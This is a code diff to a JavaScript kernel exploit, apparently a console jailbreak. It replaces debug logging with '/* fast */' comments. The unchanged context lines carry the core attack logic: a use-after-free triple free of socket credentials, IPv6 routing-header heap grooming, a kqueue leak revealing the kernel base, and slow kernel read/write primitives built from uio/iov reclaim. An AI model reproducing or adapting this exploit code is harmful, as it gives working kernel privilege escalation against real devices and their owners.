@@ -60,7 +60,7 @@ function netcontrol_netevent(sock, event) {
 }
 
 async function spawn_iov_workers() {
-  logger.debug("Spawn iov workers...");
+  /* fast */
 
   for (let i = 0; i < iov_workers.length; i++) {
     iov_workers[i] = new RPCWorker(`iov_worker_${i}`);
@@ -103,11 +103,11 @@ async function spawn_iov_workers() {
     await iov_workers[i].execute("kinit");
   }
 
-  logger.debug("iov workers spawned !!");
+  /* fast */
 }
 
 async function spawn_uio_workers() {
-  logger.debug("Spawn uio workers...");
+  /* fast */
 
   for (let i = 0; i < uio_workers.length; i++) {
     uio_workers[i] = new RPCWorker(`uio_worker_${i}`);
@@ -167,7 +167,7 @@ async function spawn_uio_workers() {
     await uio_workers[i].execute("kinit");
   }
 
-  logger.debug("uio workers spawned !!");
+  /* fast */
 }
 
 function stop_iov_workers() {
@@ -176,11 +176,11 @@ function stop_iov_workers() {
       continue;
     }
 
-    logger.debug(`terminate worker ${iov_worker.name}...`);
+    /* fast */
 
     iov_worker.terminate();
 
-    logger.debug(`${iov_worker.name} worker terminated !!`);
+    /* fast */
   }
 }
 
@@ -190,11 +190,11 @@ function stop_uio_workers() {
       continue;
     }
 
-    logger.debug(`terminate worker ${uio_worker.name}...`);
+    /* fast */
 
     uio_worker.terminate();
 
-    logger.debug(`${uio_worker.name} worker terminated !!`);
+    /* fast */
   }
 }
 
@@ -213,7 +213,7 @@ function find_twins() {
 
       const idx = arw.view(leak_rthdr0_addr).getInt32(4, true); // ip6_rthdr0.ip6r0_reserved
       if (idx !== i) {
-        logger.debug(`Found twins after ${i} iterations !!`);
+        /* fast */
 
         twins[0] = ipv6_socks[i];
         twins[1] = ipv6_socks[idx];
@@ -242,7 +242,7 @@ function find_triplet(master, slave) {
 
     const idx = arw.view(leak_rthdr0_addr).getInt32(4, true); // ip6_rthdr0.ip6r0_reserved
     if (ipv6_socks[idx] !== master && ipv6_socks[idx] !== slave) {
-      logger.debug(`Found triplet after ${i} iterations !!`);
+      /* fast */
       return ipv6_socks[idx];
     }
   }
@@ -313,8 +313,8 @@ async function setup() {
   uio_ss[0] = arw.view(pair_addr).getInt32(0, true);
   uio_ss[1] = arw.view(pair_addr).getInt32(4, true);
 
-  logger.debug(`iov_ss: ${iov_ss}`);
-  logger.debug(`uio_ss: ${uio_ss}`);
+  /* fast */
+  /* fast */
 
   mem.free(pair_addr);
 
@@ -405,7 +405,7 @@ async function ucred_triple_free() {
     try {
       // Create dummy socket to be registered and then closed
       const dummy_sock = make_socket(AF_UNIX, SOCK_STREAM);
-      logger.debug(`dummy_sock: ${dummy_sock}`);
+      /* fast */
 
       // Register dummy socket
       netcontrol_netevent(dummy_sock, NETCONTROL_NETEVENT_SET_QUEUE);
@@ -422,7 +422,7 @@ async function ucred_triple_free() {
 
       // Reclaim dummy_sock fd
       uaf_sock = make_socket(AF_UNIX, SOCK_STREAM);
-      logger.debug(`uaf_sock: ${uaf_sock}`);
+      /* fast */
 
       if (uaf_sock !== dummy_sock) {
         throw new Error(`Unable to reclaim fd ${dummy_sock} !!`);
@@ -468,7 +468,7 @@ async function ucred_triple_free() {
       // Free one
       free_rthdr(twins[1]);
 
-      logger.debug("Signaling work to iov workers...");
+      /* fast */
 
       let reclaimed = false;
 
@@ -487,7 +487,7 @@ async function ucred_triple_free() {
 
         const cr_refcnt = arw.view(leak_rthdr0_addr).getInt32(0, true);
         if (cr_refcnt === 1) {
-          logger.debug(`Set cr_refcnt back to 1 after ${i} iterations !!`);
+          /* fast */
           reclaimed = true;
           break;
         }
@@ -504,7 +504,7 @@ async function ucred_triple_free() {
         }
       }
 
-      logger.debug("iov workers work done !!");
+      /* fast */
 
       if (!reclaimed) {
         throw new Error("Unable to set cr_refcnt back to 1 !!");
@@ -587,7 +587,7 @@ function leak_kqueue() {
 
     const kq_hdr = arw.view(leak_rthdr0_addr).getBInt(8, true);
     if (kq_hdr.eq(0x1430000)) {
-      logger.debug(`Leaked kqueue after ${i} iterations !!`);
+      /* fast */
       leaked = true;
       break;
     }
@@ -607,8 +607,8 @@ function leak_kqueue() {
   kq_fdp = arw.view(leak_rthdr0_addr).getBInt(0x98, true);
   kernel_base = kl_lock.sub(constants.KL_LOCK);
 
-  logger.debug(`kq_fdp: ${kq_fdp}`);
-  logger.debug(`kl_lock: ${kl_lock}`);
+  /* fast */
+  /* fast */
 
   logger.info(`kernel base: ${kernel_base}`);
 
@@ -619,7 +619,7 @@ function leak_kqueue() {
 
   triplets[2] = find_triplet(triplets[0], triplets[1]);
 
-  logger.debug(`Found triplet: ${triplets} !!`);
+  /* fast */
 
   logger.info("Leak kqueue completed !!");
 }
@@ -653,7 +653,7 @@ async function kread_slow(addr, size) {
   // Free one
   free_rthdr(triplets[2]);
 
-  logger.debug("Signaling work to uio workers...");
+  /* fast */
 
   let reclaimed = false;
 
@@ -672,7 +672,7 @@ async function kread_slow(addr, size) {
 
     const iov_len = arw.view(leak_rthdr0_addr).getInt32(8, true);
     if (iov_len === NUM_UIO_IOV) {
-      logger.debug(`Reclaim with uio after ${i} iterations !!`);
+      /* fast */
       reclaimed = true;
       break;
     }
@@ -696,7 +696,7 @@ async function kread_slow(addr, size) {
     }
   }
 
-  logger.debug("uio workers work done !!");
+  /* fast */
 
   if (!reclaimed) {
     throw new Error("Unable to reclaim with uio !!");
@@ -719,7 +719,7 @@ async function kread_slow(addr, size) {
   // Free second one
   free_rthdr(triplets[1]);
 
-  logger.debug("Signaling work to iov workers...");
+  /* fast */
 
   reclaimed = false;
 
@@ -739,7 +739,7 @@ async function kread_slow(addr, size) {
 
     const uio_segflg = arw.view(leak_rthdr0_addr).getInt32(0x20, true);
     if (uio_segflg === UIO_SYSSPACE) {
-      logger.debug(`Reclaim uio with iov after ${i} iterations !!`);
+      /* fast */
       reclaimed = true;
       break;
     }
@@ -756,7 +756,7 @@ async function kread_slow(addr, size) {
     }
   }
 
-  logger.debug("iov workers work done !!");
+  /* fast */
 
   if (!reclaimed) {
     throw new Error("Unable to reclaim uio with iov !!");
@@ -803,7 +803,7 @@ async function kread_slow(addr, size) {
     throw new SyscallError(`Unable to write to fd ${iov_ss[0]} !!`);
   }
 
-  logger.debug(`Found triplet: ${triplets} !!`);
+  /* fast */
 
   if (typeof leak_buf === "undefined") {
     throw new Error(`Unable to kread ${addr} !!`);
@@ -830,7 +830,7 @@ async function kwrite_slow(dst, src, size) {
   // Free one
   free_rthdr(triplets[2]);
 
-  logger.debug("Signaling work to uio workers...");
+  /* fast */
 
   let reclaimed = false;
 
@@ -849,7 +849,7 @@ async function kwrite_slow(dst, src, size) {
 
     const iov_len = arw.view(leak_rthdr0_addr).getInt32(8, true);
     if (iov_len === NUM_UIO_IOV) {
-      logger.debug(`Reclaim with uio after ${i} iterations !!`);
+      /* fast */
       reclaimed = true;
       break;
     }
@@ -864,7 +864,7 @@ async function kwrite_slow(dst, src, size) {
     await Promise.all(uio_tasks);
   }
 
-  logger.debug("uio workers work done !!");
+  /* fast */
 
   if (!reclaimed) {
     throw new Error("Unable to reclaim with uio !!");
@@ -887,7 +887,7 @@ async function kwrite_slow(dst, src, size) {
   // Free second one
   free_rthdr(triplets[1]);
 
-  logger.debug("Signaling work to iov workers...");
+  /* fast */
 
   reclaimed = false;
 
@@ -907,7 +907,7 @@ async function kwrite_slow(dst, src, size) {
 
     const uio_segflg = arw.view(leak_rthdr0_addr).getInt32(0x20, true);
     if (uio_segflg === UIO_SYSSPACE) {
-      logger.debug(`Reclaim uio with iov after ${i} iterations !!`);
+      /* fast */
       reclaimed = true;
       break;
     }
@@ -924,7 +924,7 @@ async function kwrite_slow(dst, src, size) {
     }
   }
 
-  logger.debug("iov workers work done !!");
+  /* fast */
 
   if (!reclaimed) {
     throw new Error("Unable to reclaim uio with iov !!");
@@ -954,7 +954,7 @@ async function kwrite_slow(dst, src, size) {
     throw new SyscallError(`Unable to write to fd ${iov_ss[0]} !!`);
   }
 
-  logger.debug(`Found triplet: ${triplets} !!`);
+  /* fast */
 }
 
 async function kread8_slow(addr) {
@@ -964,7 +964,7 @@ async function kread8_slow(addr) {
 
 function remove_uaf_file() {
   const uaf_fp = fget(uaf_sock);
-  logger.debug(`uaf_fp: ${uaf_fp}`);
+  /* fast */
 
   // Remove uaf sock
   fput(uaf_sock, 0);
@@ -976,7 +976,7 @@ function remove_uaf_file() {
     const sock = make_socket(AF_UNIX, SOCK_STREAM);
 
     if (fget(sock).eq(uaf_fp)) {
-      logger.debug(`reclaimed uaf fp with fd ${sock}, removing...`);
+      /* fast */
       fput(sock, 0);
       removed++;
     }
@@ -994,19 +994,19 @@ async function make_karw() {
   logger.info("Initiate kernel ARW...");
 
   fdt_ofiles = await kread8_slow(kq_fdp);
-  logger.debug(`fdt_ofiles: ${fdt_ofiles}`);
+  /* fast */
 
   const master_pipe_fp = await kread8_slow(fdt_ofiles.add(master_pipe[0] * FILEDESCENT_SIZE));
-  logger.debug(`master_pipe_fp: ${master_pipe_fp}`);
+  /* fast */
 
   const slave_pipe_fp = await kread8_slow(fdt_ofiles.add(slave_pipe[0] * FILEDESCENT_SIZE));
-  logger.debug(`slave_pipe_fp: ${slave_pipe_fp}`);
+  /* fast */
 
   const master_pipe_f_data = await kread8_slow(master_pipe_fp);
-  logger.debug(`master_pipe_f_data: ${master_pipe_f_data}`);
+  /* fast */
 
   const slave_pipe_f_data = await kread8_slow(slave_pipe_fp);
-  logger.debug(`slave_pipe_f_data: ${slave_pipe_f_data}`);
+  /* fast */
 
   const pipe_buf = pipebuf.new();
 
